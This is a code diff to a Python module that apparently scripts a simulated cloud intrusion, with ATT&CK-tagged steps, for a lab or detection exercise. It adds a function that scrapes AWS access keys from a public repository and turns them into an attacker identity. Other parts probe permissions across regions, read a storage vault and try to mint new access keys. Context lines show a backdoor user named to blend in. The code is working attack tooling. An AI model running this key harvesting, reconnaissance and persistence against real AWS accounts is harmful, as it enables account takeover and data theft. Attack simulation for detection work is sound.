@@ -13,10 +13,11 @@ from __future__ import annotations
 
 import json
 import os
+from pathlib import Path
 
 from botocore.exceptions import ClientError
 
-from . import realm
+from . import leaks, realm
 
 BACKDOOR_USER = "svc-backup-sync"  # named to blend in
 MISTLETOE = "mistletoe"
@@ -31,16 +32,34 @@ def _try(fn) -> str:
         return e.response["Error"]["Code"]
 
 
+def harvest(public_repo: Path) -> tuple[realm.Actor, dict]:
+    """Loki's scraper: run a secret scanner over a public repository, exactly
+    what bots do to every push on GitHub. Returns the stolen key as an actor."""
+    found = []
+    for f in leaks.files(public_repo):
+        found += leaks.secrets_in(f.read_text(encoding="utf-8", errors="replace"))
+    key_id = next(s for s in found if s.startswith("AKIA"))
+    secret = next(s for s in found if len(s) == 40 and not s.startswith("AKIA"))
+    report = leaks.scan(public_repo)
+    return realm.Actor("hodr", key_id, secret, realm.IP_LOKI, realm.UA_LOKI), report
+
+
 def attack(endpoint: str, hodr_key: realm.Actor, trail_name: str = realm.TRAIL_NAME,
-           kms_key_id: str | None = None, bucket: str = realm.VAULT_BUCKET) -> dict:
+           kms_key_id: str | None = None, bucket: str = realm.VAULT_BUCKET, leak: dict | None = None) -> dict:
     steps: list[dict] = []
 
     def step(technique: str, tactic: str, what: str, result: str):
         steps.append({"technique": technique, "tactic": tactic, "what": what, "result": result, "at": realm.iso()})
 
-    as_hodr = lambda svc: realm.client(svc, hodr_key, endpoint)  # noqa: E731
+    as_hodr = lambda svc, region=realm.REGION: realm.client(svc, hodr_key, endpoint, region)  # noqa: E731
 
-    # 1. Initial access: the key was committed to a public dotfiles repo.
+    # 0. Credential access: the key was committed to a public dotfiles repo.
+    if leak:
+        first = leak["leaks"][0]
+        step("T1552.001", "Credential Access", f"Scraped Höðr's public dotfiles: {first['title']} {first['preview']} "
+             f"in {first['file']}", f"{len(leak['leaks'])} secret(s) found")
+
+    # 1. Initial access: is the key alive? (GetCallerIdentity needs no permission.)
     who = as_hodr("sts").get_caller_identity()["Arn"]
     step("T1078.004", "Initial Access", f"Logged in with Höðr's leaked access key from {realm.IP_LOKI} ({who})", "ok")
 
@@ -53,6 +72,7 @@ def attack(endpoint: str, hodr_key: realm.Actor, trail_name: str = realm.TRAIL_N
         "ec2:DescribeInstances": lambda: as_hodr("ec2").describe_instances(),
         "kms:ListKeys": lambda: as_hodr("kms").list_keys(),
         "cloudtrail:DescribeTrails": lambda: as_hodr("cloudtrail").describe_trails(),
+        "ec2:DescribeInstances(us-east-1)": lambda: as_hodr("ec2", "us-east-1").describe_instances(),
         "s3:ListObjects(vault)": lambda: as_hodr("s3").list_objects_v2(Bucket=bucket),
     }
     results = {name: _try(fn) for name, fn in probes.items()}
@@ -113,9 +133,10 @@ def retry(endpoint: str, credentials: list[dict], bucket: str = realm.VAULT_BUCK
     for c in credentials:
         actor = realm.Actor(c["user"], c["access_key"], c["secret"], realm.IP_LOKI, realm.UA_LOKI)
         s3, iam = realm.client("s3", actor, endpoint), realm.client("iam", actor, endpoint)
-        for name, fn in {
-            "s3:ListObjects(vault)": lambda: s3.list_objects_v2(Bucket=bucket),
-            "iam:CreateAccessKey": lambda: iam.create_access_key(UserName=actor.name),
-        }.items():
-            out.append({"user": c["user"], "access_key": c["access_key"], "call": name, "result": _try(fn)})  # noqa: B023 (called now)
+        calls = {
+            "s3:ListObjects(vault)": lambda s3=s3: s3.list_objects_v2(Bucket=bucket),
+            "iam:CreateAccessKey": lambda iam=iam, user=actor.name: iam.create_access_key(UserName=user),
+        }
+        for name, fn in calls.items():
+            out.append({"user": c["user"], "access_key": c["access_key"], "call": name, "result": _try(fn)})
     return out
